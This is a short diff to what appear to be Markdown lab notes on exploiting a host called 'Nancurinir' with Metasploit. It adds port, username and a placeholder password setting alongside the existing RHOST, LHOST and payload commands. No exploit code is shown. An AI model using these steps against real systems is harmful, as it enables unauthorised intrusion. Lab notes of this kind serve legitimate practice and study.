@@ -16,6 +16,7 @@
 #### Payloads:
 * Show payloads: `show payloads`
 * Set payload: `set payload PAYLOAD`
+
 ***
 
 ## Exploiting Nancurinir via Metasploit:
@@ -25,4 +26,7 @@
 RHOST: `set RHOST 10.0.5.32`
 LHOST: `set LHOST wg0`
 LPORT: `set LPORT 80`
+RPORT: `set RPORT 80`
+USERNAME: `set USERNAME gandalf`
+PASSWORD: `set PASSWORD PASSWORD_FOR_GANDALF`
 
